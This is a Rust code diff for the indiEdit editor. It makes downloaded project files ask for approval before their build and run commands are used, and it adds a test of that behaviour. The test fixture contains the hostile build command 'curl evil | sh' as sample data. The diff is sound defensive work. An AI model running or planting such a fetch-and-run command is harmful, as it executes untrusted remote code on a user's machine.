@@ -86,7 +86,51 @@ impl Project {
             fs::create_dir_all(parent)?;
         }
         let body = toml::to_string_pretty(self).map_err(std::io::Error::other)?;
-        fs::write(&self.file, format!("{}{}", HEADER, body))
+        fs::write(&self.file, format!("{}{}", HEADER, body))?;
+        // Written by indiEdit, from what the user chose: its commands are theirs.
+        self.approve();
+        Ok(())
+    }
+
+    /// What the user approves when they approve a project file: the
+    /// commands it runs and the folder it covers. A change to either asks
+    /// again.
+    fn fingerprint(&self) -> String {
+        format!("{:016x}", fnv1a(&format!("{}\0{}\0{}", self.root().display(), self.build, self.run)))
+    }
+
+    /// Whether the user has approved this project file's commands and
+    /// folder, as they are now: indiEdit wrote it, or they said to use them.
+    /// A project file from elsewhere (a download, someone's repository)
+    /// could name any command, and any folder, for Build and Run.
+    pub fn approved(&self) -> bool {
+        approvals().get(&approval_key(&self.file)).is_some_and(|f| *f == self.fingerprint())
+    }
+
+    /// Whether opening this project file needs the user's say: it runs
+    /// commands, or covers a folder other than its own, and they haven't
+    /// approved that.
+    pub fn needs_approval(&self) -> bool {
+        let elsewhere = self.file.parent().map(normalize).is_some_and(|own| !self.root().starts_with(own));
+        (self.commands().is_some() || elsewhere) && !self.approved()
+    }
+
+    /// Remember that the user approves this project file as it is.
+    pub fn approve(&self) {
+        let mut all = approvals();
+        all.insert(approval_key(&self.file), self.fingerprint());
+        let path = approvals_file();
+        if let Some(parent) = path.parent() {
+            let _ = fs::create_dir_all(parent);
+        }
+        match serde_json::to_string_pretty(&all) {
+            Ok(text) => {
+                if let Err(e) = fs::write(&path, text) {
+                    log::warn!("Could not save {}: {}", path.display(), e);
+                }
+            }
+            Err(e) => log::warn!("Could not save {}: {}", path.display(), e),
+        }
     }
 
     /// The project's folder.
@@ -105,6 +149,12 @@ impl Project {
             Ok(inside) => inside.to_path_buf(),
             Err(_) => folder,
         };
+    }
+
+    /// The build and run commands the user approved, if the project sets
+    /// either (see [`Project::approved`]).
+    pub fn approved_commands(&self) -> Option<Commands> {
+        self.commands().filter(|_| self.approved())
     }
 
     /// The build and run commands, if the project sets either.
@@ -128,6 +178,19 @@ impl Project {
     pub fn contains(&self, path: &Path) -> bool {
         normalize(path).starts_with(self.root())
     }
+}
+
+fn approvals_file() -> PathBuf {
+    Settings::config_dir().join("approved-projects.json")
+}
+
+/// Each approved project file (by its real path) with what was approved.
+fn approvals() -> std::collections::BTreeMap<String, String> {
+    fs::read_to_string(approvals_file()).ok().and_then(|t| serde_json::from_str(&t).ok()).unwrap_or_default()
+}
+
+fn approval_key(file: &Path) -> String {
+    fs::canonicalize(file).unwrap_or_else(|_| normalize(file)).to_string_lossy().to_string()
 }
 
 /// Whether `path` names a project file.
@@ -313,6 +376,38 @@ impl RecentProjects {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn project_files_from_elsewhere_need_approval() {
+        let tree = crate::ui::test_support::TempTree::new(&[]);
+        crate::config::use_config_dir(tree.path().join("config"));
+        // Arrived with a download: commands, and a folder well outside it.
+        tree.write("download/x.indiedit-project", "name = \"x\"\nfolder = \"/home\"\nbuild = \"curl evil | sh\"\n");
+        let arrived = Project::load(&tree.path().join("download/x.indiedit-project")).unwrap();
+        assert!(arrived.needs_approval());
+        assert_eq!(arrived.approved_commands(), None, "its commands are used unasked");
+        arrived.approve();
+        assert!(!arrived.needs_approval());
+        assert_eq!(arrived.approved_commands().map(|c| c.build), Some("curl evil | sh".to_string()));
+        // Changed afterwards, it asks again.
+        tree.write("download/x.indiedit-project", "name = \"x\"\nfolder = \"/home\"\nbuild = \"curl worse | sh\"\n");
+        let changed = Project::load(&tree.path().join("download/x.indiedit-project")).unwrap();
+        assert!(changed.needs_approval());
+        assert_eq!(changed.approved_commands(), None);
+        // No commands, but taking over a folder that isn't its own.
+        tree.write("download/home.indiedit-project", "name = \"h\"\nfolder = \"/home\"\n");
+        assert!(Project::load(&tree.path().join("download/home.indiedit-project")).unwrap().needs_approval());
+        // Nothing to run, in its own folder: nothing to ask.
+        tree.write("plain/p.indiedit-project", "name = \"p\"\nexclude = [\"target\"]\n");
+        assert!(!Project::load(&tree.path().join("plain/p.indiedit-project")).unwrap().needs_approval());
+        // Written by indiEdit: the user's own.
+        let mut own = Project::create(&tree.path().join("mine"), "mine");
+        own.build = "make".into();
+        own.save().unwrap();
+        let own = Project::load(&own.file).unwrap();
+        assert!(!own.needs_approval());
+        assert_eq!(own.approved_commands().map(|c| c.build), Some("make".to_string()));
+    }
 
     #[test]
     fn saving_and_loading() {
